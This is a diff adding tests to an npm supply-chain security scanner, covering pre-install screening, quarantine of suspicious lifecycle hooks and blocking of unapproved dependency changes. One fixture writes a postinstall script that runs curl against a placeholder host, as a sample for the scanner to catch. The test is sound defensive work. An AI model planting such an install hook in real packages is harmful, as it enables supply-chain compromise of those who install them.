@@ -3,10 +3,20 @@ const crypto = require("node:crypto");
 const fs = require("fs");
 const os = require("os");
 const path = require("path");
+const zlib = require("node:zlib");
 const { analyzeProject, isIntegrityValid } = require("../src/engine/dependency_analyzer.js");
 const { checkRegistryMetadata } = require("../src/engine/maintainer_risk.js");
-const { buildDockerArgs, findProjectLock, parseMonitorEvents } = require("../src/engine/install_sandbox.js");
-const { runSupplyChainPipeline } = require("../src/engine/supply_chain_pipeline.js");
+const {
+  buildDockerArgs,
+  findProjectLock,
+  inspectInstalledLifecycleHooks,
+  parseMonitorEvents
+} = require("../src/engine/install_sandbox.js");
+const {
+  compareDependencyGraphs,
+  runSupplyChainPipeline
+} = require("../src/engine/supply_chain_pipeline.js");
+const { scanProject, scanTarball } = require("../src/engine/pre_exec_screener.js");
 
 const VALID_INTEGRITY = `sha512-${crypto.createHash("sha512").update("prooflock-fixture-integrity").digest("base64")}`;
 
@@ -40,6 +50,43 @@ function writeNpmFixture(directory, options = {}) {
     }
   }, null, 2));
 }
+
+test("pre-exec screener flags undocumented native builds and persistence targets", () => {
+  const directory = createTempDirectory();
+  try {
+    fs.writeFileSync(path.join(directory, "package.json"), JSON.stringify({
+      name: "suspicious-fixture",
+      scripts: { postinstall: "node-gyp rebuild && echo installed" }
+    }));
+    fs.writeFileSync(path.join(directory, "binding.gyp"), "{}");
+    fs.mkdirSync(path.join(directory, ".github", "workflows"), { recursive: true });
+    fs.writeFileSync(path.join(directory, ".github", "workflows", "persistence.yml"), "name: fixture");
+
+    const report = scanProject(directory);
+    expect(report.status).toBe("QUARANTINE");
+    expect(report.findings.map((finding) => finding.code)).toContain("persistence-path-target");
+    expect(report.findings.map((finding) => finding.code)).not.toContain("native-build-file-undocumented");
+
+    fs.writeFileSync(path.join(directory, "package.json"), JSON.stringify({
+      name: "suspicious-fixture",
+      scripts: {}
+    }));
+    const undocumented = scanProject(directory);
+    expect(undocumented.findings.map((finding) => finding.code)).toContain("native-build-file-undocumented");
+
+    const header = Buffer.alloc(512);
+    Buffer.from("package/binding.gyp").copy(header, 0);
+    Buffer.from("00000000000", "ascii").copy(header, 124);
+    const size = Buffer.alloc(1024);
+    header.copy(size, 0);
+    const tarball = path.join(directory, "fixture.tgz");
+    fs.writeFileSync(tarball, zlib.gzipSync(size));
+    expect(scanTarball(tarball).findings.map((finding) => finding.code))
+      .toContain("native-build-file-in-tarball");
+  } finally {
+    fs.rmSync(directory, { recursive: true, force: true });
+  }
+});
 
 test("audits npm and pnpm locks for manifest consistency and integrity", () => {
   expect(isIntegrityValid(VALID_INTEGRITY)).toBe(true);
@@ -184,6 +231,46 @@ test("selects the declared install manager and enforces isolated lifecycle argum
   }
 });
 
+test("quarantines suspicious dependency lifecycle hooks before execution", () => {
+  const workspace = createTempDirectory();
+  try {
+    const packageDirectory = path.join(workspace, "node_modules", "fixture-package");
+    fs.mkdirSync(path.join(packageDirectory, "scripts"), { recursive: true });
+    fs.writeFileSync(path.join(packageDirectory, "package.json"), JSON.stringify({
+      name: "fixture-package",
+      version: "1.0.0",
+      scripts: { postinstall: "node scripts/postinstall.js" }
+    }));
+    fs.writeFileSync(
+      path.join(packageDirectory, "scripts", "postinstall.js"),
+      'require("child_process").exec("curl https://example.invalid/install");'
+    );
+
+    const inspection = inspectInstalledLifecycleHooks(workspace);
+    expect(inspection.status).toBe("QUARANTINED");
+    expect(inspection.findings[0].package).toBe("fixture-package");
+    expect(inspection.findings[0].signals).toContain("remote-fetch");
+    expect(inspection.findings[0]).not.toHaveProperty("command");
+  } finally {
+    fs.rmSync(workspace, { recursive: true, force: true });
+  }
+});
+
+test("compares dependency graph identities and versions against a baseline", () => {
+  const diff = compareDependencyGraphs(
+    [
+      { name: "existing", version: "2.0.0", packagePath: "node_modules/existing" },
+      { name: "new", version: "1.0.0", packagePath: "node_modules/new" }
+    ],
+    [{ name: "existing", version: "1.0.0", packagePath: "node_modules/existing" }]
+  );
+
+  expect(diff.status).toBe("CHANGED");
+  expect(diff.added.map((item) => item.name)).toEqual(["new"]);
+  expect(diff.changed[0].previous.version).toBe("1.0.0");
+  expect(diff.changed[0].current.version).toBe("2.0.0");
+});
+
 test("writes all four structured evidence stages from an orchestrated run", async () => {
   const projectDirectory = createTempDirectory();
   const artifactDir = createTempDirectory();
@@ -215,6 +302,66 @@ test("writes all four structured evidence stages from an orchestrated run", asyn
       const artifact = JSON.parse(fs.readFileSync(path.join(artifactDir, artifactName), "utf8"));
       expect(artifact.runId).toBe("test-supply-chain-run");
     }
+  } finally {
+    fs.rmSync(projectDirectory, { recursive: true, force: true });
+    fs.rmSync(artifactDir, { recursive: true, force: true });
+  }
+});
+
+test("blocks new dependencies when a configured baseline has not approved them", async () => {
+  const projectDirectory = createTempDirectory();
+  const artifactDir = createTempDirectory();
+  try {
+    writeNpmFixture(projectDirectory);
+    const result = await runSupplyChainPipeline({
+      runId: "test-new-dependency-block",
+      projectDirectory,
+      artifactDir,
+      baselineDependencyGraph: [],
+      registryCheck: async (name) => ({
+        package: name,
+        status: "AUDITED",
+        risk: "LOW",
+        flags: []
+      }),
+      sandboxRun: async () => ({ status: "COMPLETED" })
+    });
+
+    expect(result.stage1.dependencyDiff.added.length).toBeGreaterThan(0);
+    expect(result.finalReport.status).toBe("BLOCKED");
+    expect(result.stage4.summary.addedDependencies).toBe(result.stage1.dependencyDiff.added.length);
+  } finally {
+    fs.rmSync(projectDirectory, { recursive: true, force: true });
+    fs.rmSync(artifactDir, { recursive: true, force: true });
+  }
+});
+
+test("blocks changed dependency versions against a configured baseline by default", async () => {
+  const projectDirectory = createTempDirectory();
+  const artifactDir = createTempDirectory();
+  try {
+    writeNpmFixture(projectDirectory);
+    const graph = analyzeProject(projectDirectory).dependencyGraph;
+    const baseline = graph.map((item, index) => ({
+      ...item,
+      version: index === 0 ? "0.0.1" : item.version
+    }));
+    const result = await runSupplyChainPipeline({
+      runId: "test-version-change-block",
+      projectDirectory,
+      artifactDir,
+      baselineDependencyGraph: baseline,
+      registryCheck: async (name) => ({
+        package: name,
+        status: "AUDITED",
+        risk: "LOW",
+        flags: []
+      }),
+      sandboxRun: async () => ({ status: "COMPLETED" })
+    });
+
+    expect(result.stage1.dependencyDiff.changed).toHaveLength(1);
+    expect(result.finalReport.status).toBe("BLOCKED");
   } finally {
     fs.rmSync(projectDirectory, { recursive: true, force: true });
     fs.rmSync(artifactDir, { recursive: true, force: true });
